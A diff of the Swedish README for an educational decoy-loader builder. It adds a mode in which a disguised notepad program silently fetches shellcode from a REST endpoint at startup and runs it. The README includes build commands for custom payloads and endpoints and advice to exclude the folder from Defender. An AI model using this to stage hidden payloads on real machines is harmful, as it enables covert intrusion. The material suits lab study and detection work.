@@ -24,7 +24,7 @@ Språk: [English](README.md) | **Svenska**
 > [!WARNING]
 > **Endast för isolerad labbmiljö.** NorthDetect Loader bygger ett program som visar ett vanligt fönster medan dold kod körs i bakgrunden. Det är tekniken en trojan använder. Kör det bara på system du äger, eller där du har skriftligt tillstånd. Att lura någon att köra en dold last är olovlig åtkomst till en dator, oavsett avsikten.
 >
-> Demolasten som följer med är ofarlig: den öppnar bara Kalkylatorn. Microsoft Defender känner ändå igen den som `Trojan:Win64/Meterpreter.E`. Verktyget försöker inte smita förbi antivirus, och det är inte byggt för det.
+> Demolasten som följer med är ofarlig: den öppnar bara Kalkylatorn. Microsoft Defender känner ändå igen den som `Trojan:Win64/Meterpreter.E`. Verktyget försöker inte smita förbi antivirus, och det är inte byggt för det. Ett program byggt med `--endpoint` innehåller ingen last: det ber en REST-endpoint om shellcoden och kör svaret, varje gång det startar.
 
 ## Innehåll
 
@@ -46,11 +46,11 @@ Språk: [English](README.md) | **Svenska**
 
 NorthDetect Loader är en byggare för utbildning. Från en C-källfil skapar den ett 64-bitars Windows-program som ser ut och fungerar som ett vanligt program: ett anteckningsblock eller ett kalkylark. Fönstret fungerar. Man kan skriva i det och använda dess menyer.
 
-Samtidigt kör programmet en last (shellcode) i en egen tråd, som användaren inte ser. Utan `--payload` är det projektets demolast: Kalkylatorn öppnas och mer händer inte. I ett isolerat labb kan `--payload` ge en egen lastfil, och `--endpoint` kan hämta lasten från en REST-endpoint: verktyget frågar den med Pythons bibliotek `requests` och läser shellcoden ur JSON-fältet `payload`.
+Samtidigt kör programmet en last (shellcode) i en egen tråd, som användaren inte ser. Utan `--payload` är det projektets demolast: Kalkylatorn öppnas och mer händer inte. I ett isolerat labb kan `--payload` ge en egen lastfil, och `--endpoint` kan ange en REST-endpoint: programmet som byggs med `--endpoint` innehåller ingen last alls. När det startar frågar det endpointen med Windows egna WinHTTP, läser shellcoden ur JSON-fältet `payload` och kör den.
 
 Programmen har utseendet hos ett aktuellt Windows-program: Windows tema, systemteckensnittet, en egen ikon, en menyrad vars kommandon fungerar och en statusrad.
 
-Projektet hette tidigare **Decoy Loader Lab**. Version 0.1.0 ändrade namnet, dokumentationen och paketnamnet till NorthDetect Loader. Version 0.2.0 ändrade fönstrens utseende och tog bort textredigeraren som en tredje programtyp. Lasten och sättet den startas på ändrades inte i någon av versionerna.
+Projektet hette tidigare **Decoy Loader Lab**. Version 0.1.0 ändrade namnet, dokumentationen och paketnamnet till NorthDetect Loader. Version 0.2.0 ändrade fönstrens utseende och tog bort textredigeraren som en tredje programtyp. Lasten och sättet den startas på ändrades inte i någon version. Version 0.2.0 har också `--endpoint`: det byggda programmet hämtar lasten från en REST-endpoint när det startar.
 
 ### Komponenter och operativsystem
 
@@ -60,27 +60,29 @@ Projektet har flera delar som är lätta att blanda ihop:
 | --- | --- | --- |
 | **Byggaren** (`build_loader.py`) | Ett Pythonprogram som kompilerar Windows-program från en C-fil | På maskinen där du bygger, med Python och MinGW-w64 |
 | **Byggarens fönster** | Samma byggare med ett litet fönster där du väljer skal, filnamn, last och ikon. Det öppnas när `build_loader.py` startas utan argument | På samma maskiner. Det behöver Tkinter |
-| **Referensendpointen** (`endpoint_server.py`) | En liten HTTP-server på Pythons standardbibliotek som svarar med demolasten som JSON. Den är endpointen som `--endpoint` talar med i exemplen | På byggmaskinen eller i labbet. Den behöver bara Python |
-| **Windows-programmen** (`Anteckningar.exe`, `Kalkylark.exe`) | Det byggaren skapar: 64-bitars Windows-program. De två i releasen ligger i mappen `windows` i repot | Bara på Windows |
+| **Referensendpointen** (`endpoint_server.py`) | En liten HTTP-server på Pythons standardbibliotek som svarar med demolasten som JSON. Det är den endpointprogrammet talar med | På byggmaskinen eller i labbet. Den behöver bara Python |
+| **Windows-programmen** (`Anteckningar.exe`, `Kalkylark.exe`, `Anteckningar-endpoint.exe`) | Det byggaren skapar: 64-bitars Windows-program. Mappen `windows` i repot innehåller samma fem filer som releasepaketet: `Anteckningar.exe`, `Kalkylark.exe`, `Anteckningar-endpoint.exe`, `Readme.txt` och `SHA256SUMS` | Bara på Windows |
+| **Endpointprogrammet** (`Anteckningar-endpoint.exe`) | Ett program byggt med `--endpoint`: anteckningsblockets fönster, ingen last i filen. Det frågar `http://127.0.0.1:8000/payload` när det startar och kör det som kommer tillbaka | Bara på Windows, med referensendpointen på samma maskin. **Inte kört ännu:** ägaren testar det i labb-VM:en |
 | **Referensprogram** (`--reference`) | Samma två fönster, byggda utan last: ingen shellcode och ingen lasttråd. De används i exemplen och för att testa gränssnittet | Byggs var som helst, körs på Windows |
 | **Gränssnittstestet** (`ui_probe.exe`) | Ett litet program som startar ett referensprogram och kontrollerar dess fönster: titel, menyer, snabbtangenter, statusrad, ikon, layout och skala | På Windows, tillsammans med referensprogrammen |
-| **Windows-arbetsflödet** (`.github/workflows/windows-reference.yml`) | Ett arbetsflöde för GitHub Actions: på en Windows-runner kör det testerna utan last, referenspaketet med sina kontrollsummor och gränssnittstestet | På en Windows-runner hos GitHub. **Kördes 2026-12-15: alla steg godkända.** Det startar bara för hand |
+| **Windows-arbetsflödet** (`.github/workflows/windows-reference.yml`) | Ett arbetsflöde för GitHub Actions: på en Windows-runner kör det testerna utan last, referenspaketet med sina kontrollsummor och gränssnittstestet | På en Windows-runner hos GitHub. **Kördes sju gånger 2026-12-15; den sista körningen godkände alla steg.** Det startar bara för hand |
+| **Endpoint-arbetsflödet** (`.github/workflows/windows-endpoint.yml`) | Ett andra arbetsflöde, förberett för endpointprogrammet | Förberett, inte kört. Det väntar på ägaren |
 
 Vad som stöds, och vad som är verifierat:
 
 | Del | Linux | Windows | macOS |
 | --- | --- | --- | --- |
 | Byggaren, kommandorad | Testat och stöds | Kommandoraden: testad på en Windows-runner hos GitHub (Windows Server 2025). Fönstret: förväntas fungera, inte testat | Okänt |
-| Last från en REST-endpoint (`--endpoint`) och referensendpointen | Testat och stöds: 13 tester med endpointar på loopbackadressen | Samma 13 tester godkända på en Windows-runner hos GitHub. Inte testat på ett Windows 10- eller 11-skrivbord | Ej kört |
+| Last från en REST-endpoint (`--endpoint`) och referensendpointen | Testat och stöds: bygget och testerna av JSON-fältet och base64 | Testerna av JSON-fältet och base64 och bygget godkändes på en Windows-runner hos GitHub. **Endpointprogrammet självt är inte kört på Windows:** ägaren testar det i labb-VM:en | Ej kört |
 | Byggarens fönster | Testat på Linux, på virtuell display | Förväntas fungera, inte testat | Okänt |
 | Bannern, färgerna och hjälpmenyn på kommandoraden | Testat: texten, bredderna 40, 60 och 80, färgkoderna i en pseudoterminal | Texten och färgläget: testat på en Windows-runner hos GitHub. **Färgerna i sig är inte verifierade:** Windows Terminal, PowerShell och cmd har inte setts | Ej kört |
-| Automatiserade tester (`pytest`) | 41 godkända, 2 hoppade över. De två är gränssnittstesten: de kräver Windows | 34 godkända på en Windows-runner hos GitHub, de två gränssnittstesten bland dem. De 9 testerna med last kördes inte | Ej kört |
+| Automatiserade tester (`pytest`) | 58 godkända, 2 hoppade över. De två är gränssnittstesten: de kräver Windows | 52 godkända på en Windows-runner hos GitHub, de två gränssnittstesten bland dem. Testerna med last kördes inte | Ej kört |
 | Bygga releasepaketen | Testat och stöds | Referenspaketet: testat på en Windows-runner hos GitHub. Det vanliga paketet: inte testat | Ej kört |
-| Windows-programmen och referensprogrammen | Kan inte köras: det är Windows-program | Referensprogrammen kördes på en Windows-runner hos GitHub (Windows Server 2025): fönster, menyer, statusrad, ikon, layout och Om-rutan. Ägaren startade demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15: **båda öppnar Kalkylatorn.** Inget annat från den körningen är rapporterat | Kan inte köras |
+| Windows-programmen, referensprogrammen och endpointprogrammet | Kan inte köras: det är Windows-program | Referensprogrammen kördes på en Windows-runner hos GitHub (Windows Server 2025): fönster, menyer, statusrad, ikon, layout och Om-rutan. Ägaren startade demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15: **båda öppnar Kalkylatorn.** Inget annat från den körningen är rapporterat. Endpointprogrammet: inte kört, ägaren testar det i labb-VM:en | Kan inte köras |
 | Gränssnittstestet | Inte aktuellt | **Godkänt** på en Windows-runner hos GitHub: 24 och 21 kontroller, 0 misslyckade, vid 96 DPI | Inte aktuellt |
-| Windows-tester på en Windows-runner hos GitHub | Inte aktuellt | **Kördes fyra gånger 2026-12-15.** Den tredje körningen godkände alla steg med 21 tester; den fjärde, efter att `--endpoint` lades till, med 34 tester. Referenspaketets kontrollsummor stämde och gränssnittstestet godkändes för båda referensprogrammen. Arbetsflödet startar bara för hand | Inte aktuellt |
+| Windows-tester på en Windows-runner hos GitHub | Inte aktuellt | **Kördes sju gånger 2026-12-15.** Den sista körningen, [49618635680](https://github.com/jennie-cyber/northdetect-loader/actions/runs/49618635680) på commit `ec62257`, godkände alla steg med 52 tester. Referenspaketets kontrollsummor stämde och gränssnittstestet godkändes för båda referensprogrammen. Arbetsflödet startar bara för hand | Inte aktuellt |
 
-Verifierad kompatibilitet är exakt vad tabellerna säger: Linux (Kali) med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47, och en Windows-runner hos GitHub (Windows Server 2025) med Python 3.14.10, MinGW-w64 GCC 15.2.0 och GNU windres 2.46.0, för allt utom de nio testerna med last och demonstrationsprogrammen. Beroenden och versioner finns under [systemkrav](#systemkrav), gränserna under [begränsningar](#begränsningar), och varje enskild kontroll med sitt resultat i [docs/test-matrix.md](docs/test-matrix.md).
+Verifierad kompatibilitet är exakt vad tabellerna säger: Linux (Kali) med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47, och en Windows-runner hos GitHub (Windows Server 2025) med Python 3.14.10, MinGW-w64 GCC 15.2.0 och GNU windres 2.46.0, för allt utom testerna med last, demonstrationsprogrammen och endpointprogrammet. Beroenden och versioner finns under [systemkrav](#systemkrav), gränserna under [begränsningar](#begränsningar), och varje enskild kontroll med sitt resultat i [docs/test-matrix.md](docs/test-matrix.md).
 
 ### Referensprogram utan last
 
@@ -104,7 +106,7 @@ Projektet är en skoluppgift på en cybersäkerhetsutbildning med en red team-ku
 
 Syftet med projektet är att göra idén möjlig att studera på ett säkert sätt:
 
-- varje steg går att läsa i en C-fil på cirka 630 rader och en Pythonfil på cirka 630 rader;
+- varje steg går att läsa i en C-fil på cirka 770 rader och en Pythonfil på cirka 620 rader;
 - demolasten är ofarlig, så labben visar mekanismen utan att skada något;
 - gränssnittet kan studeras och testas med referensprogram som inte innehåller någon shellcode alls;
 - dokumentationen förklarar båda sidorna: hur tekniken fungerar, och hur en analytiker eller ett säkerhetsprogram känner igen den.
@@ -115,7 +117,7 @@ En del av uppgiftens exempel är **inte** implementerad: att komma in i datorn h
 
 | Kunskapsområde | Var det finns i projektet |
 | --- | --- |
-| Loaders, decoys och laster | `src/decoy_loader.c`: lasttråden och de två skalen |
+| Loaders, decoys och laster | `src/decoy_loader.c`: lasttråden och de två skalen; `src/endpoint_decode.h`: JSON-fältet och base64 |
 | Minneshantering i Windows | `VirtualAlloc`, `VirtualProtect`, `VirtualFree`: allokera, kopiera, ändra skydd, köra |
 | Trådar och processer | `CreateThread` kör lasten medan huvudtråden kör fönstret |
 | Windows API för grafiska program | Fönsterklasser, meddelandeloop, menyer, snabbtangenter, statusrad, common controls, rich edit-kontroll |
@@ -133,6 +135,7 @@ En del av uppgiftens exempel är **inte** implementerad: att komma in i datorn h
 
 - Välj ett av två skal och ett filnamn. Namnet måste sluta med `.exe`, vara 1 till 40 tecken och inte vara ett reserverat Windows-enhetsnamn som `CON` eller `NUL`.
 - Använd demolasten `src/payload_demo.h`, eller en egen rå lastfil (`.bin`) i labbet. Filens bytes bäddas in oförändrade.
+- Bygg med `--endpoint` ett program som inte innehåller någon last: det hämtar shellcoden från en REST-endpoint när det startar.
 - Bygg en referensversion med `--reference`: samma fönster utan någon last.
 - Lägg till en egen ikon (`.ico`). Utan egen ikon används skalets egen.
 - Ger varje program applikationsmanifestet och versionsinformationen.
@@ -140,7 +143,7 @@ En del av uppgiftens exempel är **inte** implementerad: att komma in i datorn h
 - Fel som användaren kan rätta rapporteras med tydliga ord, utan en traceback.
 - Skriver ut en banner med en kompassros, i färg när terminalen tillåter det, och har en hjälpmeny på engelska, eller på svenska med `--lang sv`.
 
-**Byggt program** (`src/decoy_loader.c`):
+**Byggt program** (`src/decoy_loader.c`, med `src/endpoint_decode.h` för endpointprogrammet):
 
 - Ett riktigt fönster med fungerande kontroller, kompilerat som fönsterprogram, så att inget konsolfönster visas.
 - Windows tema: knappar, rullistor och tabellen ser ut som i andra Windows-program. Ett applikationsmanifest slår på det.
@@ -150,11 +153,12 @@ En del av uppgiftens exempel är **inte** implementerad: att komma in i datorn h
 - En statusrad med sanna uppgifter: rad, kolumn och antal tecken, eller den valda raden.
 - Windows eget teckensnitt för texten i fönstret.
 - Lasten körs i en egen tråd och startar före fönstret.
-- Programmet skriver inga filer, ändrar ingen registerinställning, öppnar ingen nätverksanslutning, installerar inget som överlever en omstart och ber inte om administratörsrättigheter.
+- Med `--endpoint` hämtar lasttråden shellcoden från en REST-endpoint med WinHTTP när programmet startar; en misslyckad hämtning är tyst och fönstret står kvar.
+- Programmet skriver inga filer, ändrar ingen registerinställning, installerar inget som överlever en omstart och ber inte om administratörsrättigheter. Ett program byggt utan `--endpoint` öppnar ingen nätverksanslutning; endpointprogrammet öppnar en när det startar.
 
 **Releasepaket** (`make_release.py`):
 
-- `python3 make_release.py`: en ZIP med de två demonstrationsprogrammen, en `Readme.txt` och `SHA256SUMS`.
+- `python3 make_release.py`: en ZIP med de två demonstrationsprogrammen och endpointprogrammet `Anteckningar-endpoint.exe`, en `Readme.txt` och `SHA256SUMS`.
 - `python3 make_release.py --reference`: en ZIP med de två referensprogrammen, gränssnittstestet `ui_probe.exe`, en `Readme.txt` och `SHA256SUMS`.
 
 ### NorthDetect Toolkit
@@ -166,7 +170,7 @@ NorthDetect Loader är ett fristående projekt. Det är inte en del av NorthDete
 | Dokument | Innehåll |
 | --- | --- |
 | [docs/architecture.md](docs/architecture.md) | Byggpipelinen, PE-filformatet, minne och trådar, fönster, menyer, Windows API, demolasten |
-| [docs/code-walkthrough.md](docs/code-walkthrough.md) | Varje funktion i `build_loader.py` och `src/decoy_loader.c`, och vad som är säkerhetsrelevant i den |
+| [docs/code-walkthrough.md](docs/code-walkthrough.md) | Varje funktion i `build_loader.py`, `src/decoy_loader.c` och `src/endpoint_decode.h`, och vad som är säkerhetsrelevant i den |
 | [docs/detection-analysis.md](docs/detection-analysis.md) | Defenders detektion: vad som är observerat, bekräftat och overifierat |
 | [docs/user-guide.md](docs/user-guide.md) | Bygge, labbanvändning, analyssteg, Windows-checklista, releaseprocess |
 | [docs/test-matrix.md](docs/test-matrix.md) | Varje kontroll för Linux och Windows, med resultat och hur den körs |
@@ -183,14 +187,14 @@ flowchart LR
     skin["Skal, namn, last, ikon"] --> builder["build_loader.py"]
     builder --> rc["resource.rc: versionsinformation, ikon, manifest"]
     rc --> windres["windres"]
-    builder --> payload["payload.h: demolasten eller dina egna bytes"]
-    payload --> gcc["gcc -mwindows"]
+    builder --> payload["payload.h: demolasten eller dina egna bytes; utelämnad för --reference och --endpoint"]
+    payload --> gcc["gcc -mwindows, med -DDECOY_NO_PAYLOAD eller -DDECOY_ENDPOINT och -lwinhttp"]
     windres --> gcc
     gcc --> exe["PE32+-program, GUI-subsystem"]
     exe --> release["make_release.py: ZIP med Readme.txt och SHA256SUMS"]
 ```
 
-Byggaren skriver fyra filer i en tillfällig mapp: `payload.h`, en kopia av `src/payload_demo.h` eller din lastfil som en C-array; `app.ico`; `app.manifest`; och `resource.rc`. `windres` kompilerar resursfilen, `gcc` kompilerar C-filen och länkar programmet. Med `--reference` utelämnar byggaren `payload.h` och kompilerar samma C-fil med `-DDECOY_NO_PAYLOAD`.
+Byggaren skriver fyra filer i en tillfällig mapp: `payload.h`, en kopia av `src/payload_demo.h` eller din lastfil som en C-array; `app.ico`; `app.manifest`; och `resource.rc`. `windres` kompilerar resursfilen, `gcc` kompilerar C-filen och länkar programmet. Med `--reference` utelämnar byggaren `payload.h` och kompilerar samma C-fil med `-DDECOY_NO_PAYLOAD`. Med `--endpoint` utelämnar den `payload.h` också och kompilerar med `-DDECOY_ENDPOINT=L"<adress>"` och `-lwinhttp`: adressen finns i programmet, lasten gör det inte.
 
 Inuti det byggda programmet körs lasttråden och fönstret parallellt från den första raden i `WinMain`. Detaljer, PE-filformatet och Windows API-anropen: [docs/architecture.md](docs/architecture.md). En genomgång av koden: [docs/code-walkthrough.md](docs/code-walkthrough.md).
 
@@ -200,57 +204,63 @@ Inuti det byggda programmet körs lasttråden och fönstret parallellt från den
 northdetect-loader/
 ├── build_loader.py            # Byggaren: fönster och kommandorad
 ├── make_release.py            # Bygger release-ZIP:erna med SHA256SUMS
-├── endpoint_server.py         # Referensendpointen: en last som JSON för --endpoint
+├── endpoint_server.py         # Referensendpointen: demolasten som JSON för endpointprogrammet
 ├── pytest.ini                 # Testinställningar: en start utan argument letar i mappen `tests`
 ├── src/
 │   ├── decoy_loader.c         # Det byggda programmet: fönster, menyer, skal och lasttråd
 │   ├── payload_demo.h         # Demolasten som öppnar Kalkylatorn, används utan --payload
+│   ├── endpoint_decode.h      # Läser JSON-fältet `payload` och base64 för endpointprogrammet
 │   └── icons/                 # En standardikon per skal (.ico)
 ├── loader.c, payload.h        # Steg 1: den enkla konsolloadern utan fönster
 ├── tests/
 │   ├── test_build_loader.py   # De automatiserade testerna
+│   ├── decode_probe.c         # JSON-fältet och base64 i ren C, för testerna
 │   ├── conftest.py            # Registrerar pytest-markeringen `payload`
 │   └── ui_probe.c             # Gränssnittstestet, byggt som ui_probe.exe
 ├── handover/                  # Ett tidigare förslag till NorthDetect Toolkit: ersatt, sparat som historik
 ├── docs/                      # Dokumentationen i tabellen ovan
-├── windows/                   # De två färdiga programmen med Readme.txt och SHA256SUMS: samma fyra filer som i releasepaketet
+├── windows/                   # De tre färdiga programmen med Readme.txt och SHA256SUMS: samma fem filer som i releasepaketet
 ├── README.md                  # Engelska
 ├── README.sv.md               # Svenska (den här sidan)
 ├── CHANGELOG.md
 ├── SECURITY.md
 ├── .gitignore
-└── .github/workflows/windows-reference.yml  # Windows-tester på en GitHub-runner; startar bara för hand
+├── .github/workflows/windows-reference.yml  # Windows-tester på en GitHub-runner; startar bara för hand
+└── .github/workflows/windows-endpoint.yml   # Förberett för endpointprogrammet; inte kört
 ```
 
-Filer du bygger själv (`*.exe`, `dist/`) följer inte med i versionshanteringen. De två färdiga programmen gör det: de ligger i `windows/`, så att ZIP-filen under **Code** innehåller allt, se [Installation](#installation).
+Filer du bygger själv (`*.exe`, `dist/`) följer inte med i versionshanteringen. De tre färdiga programmen gör det: de ligger i `windows/`, så att ZIP-filen under **Code** innehåller allt, se [Installation](#installation).
 
 ## Systemkrav
 
 | System | Uppgift | Status | Behövs |
 | --- | --- | --- | --- |
-| Linux (Debian, Ubuntu, Kali) | Bygga | Testat och stöds | `python3`, `gcc-mingw-w64-x86-64` och `python3-tk` för fönstret, samt `python3-requests` för `--endpoint` |
-| Windows | Köra ett byggt program | Referensprogrammen kördes på Windows Server 2025. Demonstrationsprogrammen: startade av ägaren på en Windows-maskin 2026-12-15, båda öppnar Kalkylatorn | Inget. 64-bitars Windows 10 eller senare |
-| Windows | Bygga och köra de automatiserade testerna | Testat på en Windows-runner hos GitHub: 34 av de 43 testerna. Inte testat på ett Windows 10- eller 11-skrivbord | Python 3.11 eller senare med Tk och `requests`, samt MinGW-w64, till exempel w64devkit eller MSYS2 |
+| Linux (Debian, Ubuntu, Kali) | Bygga | Testat och stöds | `python3`, `gcc-mingw-w64-x86-64`, `python3-tk` för fönstret. Inget Python-paket utöver standardbiblioteket |
+| Windows | Köra ett byggt program | Referensprogrammen kördes på Windows Server 2025. Demonstrationsprogrammen: startade av ägaren på en Windows-maskin 2026-12-15, båda öppnar Kalkylatorn. Endpointprogrammet: inte kört; ägaren testar det i labb-VM:en | Inget. 64-bitars Windows 10 eller senare. `Anteckningar-endpoint.exe` behöver också Python 3 och referensendpointen på samma maskin |
+| Windows | Bygga och köra de automatiserade testerna | Testat på en Windows-runner hos GitHub: de 52 testerna utan last. Inte testat på ett Windows 10- eller 11-skrivbord | Python 3.11 eller senare med Tk, och MinGW-w64, till exempel w64devkit eller MSYS2. Inget Python-paket utöver standardbiblioteket |
 | macOS | Bygga | Okänt | MinGW-w64 måste installeras separat |
 
-Verifierat på Linux med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47. Att bygga är testat på en Windows-runner hos GitHub (Windows Server 2025) med de 34 testerna som inte behöver last; på ett Windows-skrivbord och på macOS är det otestat. Referensprogrammen, som har samma fönster som demonstrationsprogrammen, kördes där. Ägaren startade båda demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15, och båda öppnade Kalkylatorn; inget annat från den körningen är rapporterat. Den enkla konsolloadern med samma last körde på Windows 2026-12-06.
+Verifierat på Linux med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47. Att bygga är testat på en Windows-runner hos GitHub (Windows Server 2025) med de 52 tester som inte behöver last; på ett Windows-skrivbord och på macOS är det otestat. Byggaren och referensendpointen behöver ingenting utöver Pythons standardbibliotek och Tk. Referensprogrammen, som har samma fönster som demonstrationsprogrammen, kördes där. Ägaren startade båda demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15, och båda öppnade Kalkylatorn; inget annat från den körningen är rapporterat. Den enkla konsolloadern med samma last körde på Windows 2026-12-06. Endpointprogrammet har inte körts någonstans.
 
 ## Installation
 
-Byggaren är ett Pythonprogram och behöver ingen installation: hämta projektet och kör det. De två färdiga programmen finns i repot självt, i mappen `windows`. Så innehåller ZIP-filen under **Code** allt: programmen, byggaren med sin källkod och dokumentationen.
+Byggaren är ett Pythonprogram och behöver ingen installation: hämta projektet och kör det. De tre färdiga programmen finns i repot självt, i mappen `windows`. Så innehåller ZIP-filen under **Code** allt: programmen, byggaren med sin källkod och dokumentationen.
 
 ### Windows: de färdiga programmen
 
 Klicka på den gröna knappen **Code** på repots sida och sedan på **Download ZIP**. ZIP-filen innehåller en mapp, `northdetect-loader-main`. Packa upp den, öppna mappen `windows` i den och dubbelklicka på `Anteckningar.exe` eller `Kalkylark.exe`: dess fönster öppnas och Kalkylatorn startar.
 
+`Anteckningar-endpoint.exe` är anteckningsblocket utan någon last i filen. Starta referensendpointen på samma maskin först, med Python 3: `python endpoint_server.py`. Dubbelklicka sedan på `Anteckningar-endpoint.exe`: det frågar `http://127.0.0.1:8000/payload` och kör det som kommer tillbaka, demolasten, så Kalkylatorn öppnas. Utan endpointen öppnas fönstret och mer händer inte.
+
 | Fil i mappen `windows` | Vad den är |
 | --- | --- |
 | `Anteckningar.exe` | Anteckningsblocket, med demolasten |
 | `Kalkylark.exe` | Kalkylarket, med demolasten |
+| `Anteckningar-endpoint.exe` | Anteckningsblocket, utan last i filen: det hämtar lasten från `http://127.0.0.1:8000/payload` när det startar |
 | `Readme.txt` | En kort text för den som får mappen på egen hand |
-| `SHA256SUMS` | SHA-256 för de två programmen |
+| `SHA256SUMS` | SHA-256 för de tre programmen |
 
-Microsoft Defender tar bort de två programmen om inte deras mapp är undantagen först. Följ därför steg 3 i [Verifierade ofarliga användningsexempel](#verifierade-ofarliga-användningsexempel) från dess andra punkt: undanta mappen först och packa upp sedan.
+Microsoft Defender tar bort de två demonstrationsprogrammen om inte deras mapp är undantagen först. Om den tar bort `Anteckningar-endpoint.exe` är inte känt: programmet har inte körts. Följ därför steg 3 i [Verifierade ofarliga användningsexempel](#verifierade-ofarliga-användningsexempel) från dess andra punkt: undanta mappen först och packa upp sedan.
 
 I PowerShell är samma nedladdning:
 
@@ -258,7 +268,7 @@ I PowerShell är samma nedladdning:
 curl.exe -L -o northdetect-loader-main.zip https://github.com/jennie-cyber/northdetect-loader/archive/refs/heads/main.zip
 ```
 
-Samma fyra filer är paketet `northdetect-loader-0.2.0-win64.zip` på [releasesidan](https://github.com/jennie-cyber/northdetect-loader/releases/tag/v0.2.0). Releasen har också `northdetect-loader-0.2.0-reference-win64.zip`: samma två fönster utan last, med gränssnittstestet `ui_probe.exe`. Det innehåller ingen shellcode och behöver inget undantag i Defender.
+Samma fem filer är paketet `northdetect-loader-0.2.0-win64.zip` på [releasesidan](https://github.com/jennie-cyber/northdetect-loader/releases/tag/v0.2.0). Releasen har också `northdetect-loader-0.2.0-reference-win64.zip`: samma två fönster utan last, med gränssnittstestet `ui_probe.exe`. Det innehåller ingen shellcode och behöver inget undantag i Defender.
 
 ### Linux: hämta programmet och installera byggverktygen
 
@@ -267,7 +277,7 @@ Hämta programmet, byggaren med sin källkod och sin dokumentation:
 ```bash
 git clone https://github.com/jennie-cyber/northdetect-loader.git
 cd northdetect-loader
-sudo apt install gcc-mingw-w64-x86-64 python3-tk python3-requests
+sudo apt install gcc-mingw-w64-x86-64 python3-tk
 ```
 
 Eller hämta samma sak utan Git: det är ZIP-filen under **Code**, så programmen ligger i `windows`.
@@ -284,9 +294,10 @@ Utdata:
 ```text
 Anteckningar.exe: OK
 Kalkylark.exe: OK
+Anteckningar-endpoint.exe: OK
 ```
 
-ZIP-filen under **Code** görs om vid varje nedladdning, så den har inget eget fast SHA-256-värde. De två raderna `OK` visar att programmen är de som projektet byggde.
+ZIP-filen under **Code** görs om vid varje nedladdning, så den har inget eget fast SHA-256-värde. De tre raderna `OK` visar att programmen är de som projektet byggde.
 
 ### Hämta med GitHub CLI
 
@@ -319,7 +330,7 @@ flowchart LR
 
 ### Vad som händer när programmet startar
 
-Programmet gör två saker samtidigt:
+Ett program byggt utan `--endpoint` gör två saker samtidigt:
 
 1. **Lasten körs först**, i en egen tråd:
    1. `VirtualAlloc` ber Windows om minne som får läsas och skrivas.
@@ -329,9 +340,9 @@ Programmet gör två saker samtidigt:
    5. Om lasten återvänder frigörs minnet med `VirtualFree`. Demolasten avslutar i stället sin egen tråd, så dess minne ligger kvar tills programmet avslutas.
 2. **Fönstret öppnas** och står kvar tills användaren stänger det: en menyrad, skalets innehåll och en statusrad. När fönstret stängs avslutas programmet.
 
-Ett referensprogram gör bara det andra.
+Ett referensprogram gör bara det andra. Ett endpointprogram gör det första med bytes som hämtas när det startar; misslyckas hämtningen gör det bara det andra, tyst. Se [Vad endpointprogrammet gör när det startar](#vad-endpointprogrammet-gör-när-det-startar).
 
-Programmets egen kod startar aldrig ett program: dess importtabell har ingen `WinExec`, ingen `CreateProcess` och ingen `ShellExecute`. Kalkylatorn startas av shellcoden själv, som slår upp `WinExec` vid körning. I vart och ett av de två programmen förekommer `calc.exe` en gång, inom lastens 296 bytes.
+Programmets egen kod startar aldrig ett program: dess importtabell har ingen `WinExec`, ingen `CreateProcess` och ingen `ShellExecute`. Kalkylatorn startas av shellcoden själv, som slår upp `WinExec` vid körning. I vart och ett av de två programmen förekommer `calc.exe` en gång, inom lastens 296 bytes. Detsamma gäller endpointprogrammet: dess egen kod startar inget program, och `calc.exe` förekommer inte alls i den filen, eftersom shellcoden kommer från endpointen.
 
 ```mermaid
 flowchart TD
@@ -349,7 +360,7 @@ flowchart TD
 
 | Skal | Fil i releasen | Fönster | Vad som fungerar |
 | --- | --- | --- | --- |
-| `notes` | `Anteckningar.exe` | Ett textfält | Skriv text på flera rader. Menyerna **Arkiv**, **Redigera**, **Visa** och **Hjälp**; snabbtangenterna Ctrl+N, Ctrl+Z, Ctrl+X, Ctrl+C, Ctrl+V och Ctrl+A. Statusraden visar rad, kolumn och antal tecken |
+| `notes` | `Anteckningar.exe`, `Anteckningar-endpoint.exe` | Ett textfält | Skriv text på flera rader. Menyerna **Arkiv**, **Redigera**, **Visa** och **Hjälp**; snabbtangenterna Ctrl+N, Ctrl+Z, Ctrl+X, Ctrl+C, Ctrl+V och Ctrl+A. Statusraden visar rad, kolumn och antal tecken |
 | `sheet` | `Kalkylark.exe` | Namnruta, formelrad och tabell | Klicka på en rad, så visar formelraden och statusraden den. **Kopiera rad** (Ctrl+C) kopierar raden till Urklipp. Menyerna **Arkiv**, **Redigera**, **Visa** och **Hjälp** |
 
 Alla menykommandon gör det de säger. Inget öppnar eller sparar en fil. **Hjälp → Om** säger vad programmet är: en utbildningsdemo från NorthDetect Loader.
@@ -365,13 +376,13 @@ python3 build_loader.py --skin notes --out dist/Anteckningar.exe       # anteckn
 python3 build_loader.py --skin sheet --out dist/Kalkylark.exe          # kalkylarket
 python3 build_loader.py --skin notes --reference --out dist/Anteckningar-reference.exe
 python3 build_loader.py --skin notes --payload egen.bin --out dist/Egen.exe   # bara i labbet: en egen last
-python3 build_loader.py --skin notes --endpoint http://127.0.0.1:8000/payload --out dist/Egen.exe   # lasten från en REST-endpoint
+python3 build_loader.py --skin notes --endpoint http://127.0.0.1:8000/payload --out dist/Egen.exe   # programmet hämtar lasten när det startar
 python3 build_loader.py                                              # fönstret
 python3 build_loader.py --lang sv --help                             # hjälpmenyn på svenska
 python3 build_loader.py --version
 ```
 
-Varje start skriver ut bannern, utom `--version`. Texterna är engelska som standard och svenska med `--lang sv`. Med `--endpoint` hämtas lasten först, och en rad säger var den kom ifrån: `[KLART] Last från endpointen <url>: <n> bytes`. Endpointen måste svara med status 200 och JSON `{"payload": "<shellcode i base64>"}`; certifikat verifieras, och det finns ingen option för att stänga av det. Ett lyckat bygge skriver `[KLART] Byggde <path>` och sedan filens storlek och SHA-256, och avslutas med slutkod 0. Ett felaktigt argument, eller ett fel som användaren kan rätta, skriver `[FEL  ]` och meddelandet och avslutar med slutkod 2 (på engelska `[ OK  ]` och `[FAIL ]`), och ingenting byggs. Byggaren har inga positionella argument och inga underkommandon. Programmen den bygger tar inga argument.
